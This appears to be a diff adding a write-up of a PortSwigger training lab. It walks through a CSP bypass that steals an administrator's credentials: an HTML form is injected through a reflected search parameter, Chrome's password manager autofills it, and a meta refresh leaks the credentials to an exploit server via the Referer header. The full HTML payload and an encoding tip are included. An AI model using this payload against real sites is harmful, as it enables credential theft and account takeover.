@@ -1,0 +1,33 @@
+---
+title: "Day 7: CSP bypass via password manager autofill"
+description: "12 Days of Swigmas Day 7: a self-posting form bypasses the CSP form-action policy, Chrome password manager autofill submits the administrator credentials, and a reflected meta refresh leaks them in the Referer."
+date: "2026-12-24"
+published: true
+---
+
+# Day 7: CSP bypass via password manager autofill
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+This lab demonstrates the csp-bypass skill. The objective is to log in as the administrator.
+
+**Login:** `wiener:mistletoe` (for recon)
+
+The search parameter (`/?search=...`) reflects raw HTML, but the CSP blocks inline scripts:
+
+```text
+default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self'; form-action 'self'
+```
+
+There is no `report-uri` or token policy injection and no same-origin script gadget. The bypass is the `form-action 'self'` self-posting form plus Chrome password manager autofill (Burp AT csp-bypass, "Blind trust: stealing credentials through CSP"):
+
+1. Inject a form through `?search=` with no `action`, with `username` and `password` inputs, and a `<textarea name="search">` holding the stage-two meta tags:
+
+```html
+<form><p><label>Username:</label><br><input name=username></p><p><label>Password:</label><br><input type=password name=password></p><textarea name="search"><meta name="referrer" content="unsafe-url"><meta http-equiv="refresh" content="1;url=https://EXPLOIT/?stage2=literalform"></textarea><input type=submit value=submit></form>
+```
+
+2. The victim's Chrome password manager autofills `administrator` and the saved password, then submits the GET form back to `/` (allowed by `form-action 'self'`). The URL becomes `/?username=administrator&password=...&search=<meta...>`.
+3. The reflected stage-two `<meta name="referrer" content="unsafe-url">` plus `<meta http-equiv="refresh" content="1;url=https://EXPLOIT/...">` navigates to the exploit server with the full URL in the `Referer` header, which the exploit server access log records.
+4. Important: use a literal `;` in the refresh `content` (`1;url=...`), not `%3b`. Chrome did not parse `5%3burl=...` as a refresh directive when reflected into HTML.
+5. Log in at `/login` with the captured `administrator` credentials and confirm the lab was solved.
